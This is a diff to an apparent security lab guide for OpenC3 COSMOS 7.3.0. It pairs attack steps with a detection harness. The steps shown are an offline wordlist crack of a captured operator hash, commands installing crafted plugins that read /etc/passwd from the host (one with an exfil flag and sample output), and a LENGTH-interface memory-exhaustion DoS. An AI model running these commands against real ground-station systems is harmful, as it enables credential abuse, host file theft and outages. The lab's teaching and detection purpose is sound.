@@ -34,9 +34,9 @@ a login.
 
 Files, in `challenges/`:
 
-- `cosmos_wordlist.txt` — 20,000 realistic passwords, one per line.
-- `cosmos_login.hash` — the captured operator credential (salted SHA-256).
-- `make_cosmos_wordlist.py` — regenerates both, reproducibly.
+- `cosmos_wordlist.txt`: 20,000 realistic passwords, one per line.
+- `cosmos_login.hash`: the captured operator credential (salted SHA-256).
+- `make_cosmos_wordlist.py`: regenerates both, reproducibly.
 
 Run the offline crack:
 
@@ -47,14 +47,23 @@ python3 attacks/cosmos/crack_login.py
 It recovers the password at wordlist line 15700 in well under a second, and prints
 it. Log in to your COSMOS console with it and move to step 2.
 
+**What the recovered password actually unlocks.** Set your COSMOS
+`OPENC3_SERVICE_PASSWORD` to the value the crack recovers (`Operator!2026` in the
+shipped hash). COSMOS accepts the service password verbatim as an admin API
+token: `AuthModel.verify` returns true for it, so every call in steps 2 and 3
+sends it as the `Authorization` header. One caveat: COSMOS's own admin-UI
+password is hashed with Argon2id, which a wordlist does not crack. The SHA-256
+hash here is the recovery exercise, the service password is the real token, and
+the Argon2 point is the defense lesson, not a flaw in the lab.
+
 **Why it is this fast, and what that teaches:** the hash is salted but a fast
 SHA-256, so twenty thousand candidates fall instantly. A slow KDF (argon2, bcrypt)
 and a password outside any wordlist would each end this attack on their own. The
 weak hash and the weak password compound.
 
 **This step is silent by design.** An offline crack sends nothing to the console,
-so nothing on the console can see it. The defense is not detection, it is the
-password and the hash. The *online* variant (walking the wordlist against the live
+so nothing on the console can see it. Here the defense is the password and the hash, since there is nothing to
+detect. The *online* variant (walking the wordlist against the live
 login) is loud, and `cosmos-guard` catches it as `credential-brute-force` on the
 run of failed logins. The quiet path is the one you cannot detect; that is the
 finding, not a gap.
@@ -100,6 +109,62 @@ packet costs kilobytes, so the check does not itself become the denial of servic
 
 It is last because it is a denial of service: run it and the interface it targets
 stops answering, which ends the session you were working in.
+
+## Doing it for real, against live COSMOS
+
+The pytest suite proves the detector against a faithful model of the vulnerable
+code. To run the exploits against a live COSMOS 7.3.0 you installed from OpenC3,
+use the plugins and scripts this repo ships. Build the plugins once (uses the
+COSMOS image you already pulled):
+
+```bash
+cd cosmos/target && ./build.sh      # builds a .gem per pwnsat-* plugin (MIT)
+```
+
+**147525, the TEMPLATE_FILE read.** `pwnsat-template-leak` declares
+`TEMPLATE_FILE /etc/passwd`. Install it with the token and read the file back out
+of the command template:
+
+```bash
+python3 attacks/cosmos/install_plugin.py \
+    cosmos/target/pwnsat-template-leak/pwnsat-template-leak-1.0.0.gem \
+    --password Operator!2026 --exfil PWNLEAK LEAK
+# -> exfiltrated N bytes of a host file: root:x:0:0:root:/root:/bin/sh
+```
+
+**147526, the SECRET FILE read.** `pwnsat-secret-leak` declares
+`SECRET FILE LEAK /etc/passwd`. Installing it starts the interface, which can only
+start if `Secrets#setup` read the file. The exfil is less direct than 147525: the
+bytes become a secret the interface holds, not a value you fetch back by API.
+
+```bash
+python3 attacks/cosmos/install_plugin.py \
+    cosmos/target/pwnsat-secret-leak/pwnsat-secret-leak-1.0.0.gem --password Operator!2026
+```
+
+**147510, the LENGTH DoS.** `pwnsat-dos-interface` opens a LENGTH interface with
+no max_length. Flood it and watch the interface memory climb (measured 70 MB to
+2.2 GB before the socket closed):
+
+```bash
+python3 attacks/cosmos/install_plugin.py \
+    cosmos/target/pwnsat-dos-interface/pwnsat-dos-interface-1.0.0.gem --password Operator!2026
+python3 attacks/cosmos/length_dos.py --host localhost --port 38880 --seconds 20
+```
+
+**Detection, the runtime harness.** `cosmos_guard/observer.py` is the same rules
+standing against real inputs. It scans a plugin directory for the two traversal
+directives, judges a LENGTH header, and reads login outcomes from a COSMOS log:
+
+```bash
+cd bench/cosmos-guard
+python3 -m cosmos_guard.observer scan ../../cosmos/target/pwnsat-template-leak  # 147525
+python3 -m cosmos_guard.observer scan ../../cosmos/target/pwnsat-secret-leak    # 147526
+python3 -m cosmos_guard.observer header ffffffff                                # 147510
+```
+
+`pwnsat-benign` is the clean baseline the scan must stay silent on. The full
+evidence record, with the live numbers, is in `cosmos/VERIFICATION.md`.
 
 ## Remoteness, stated plainly
 
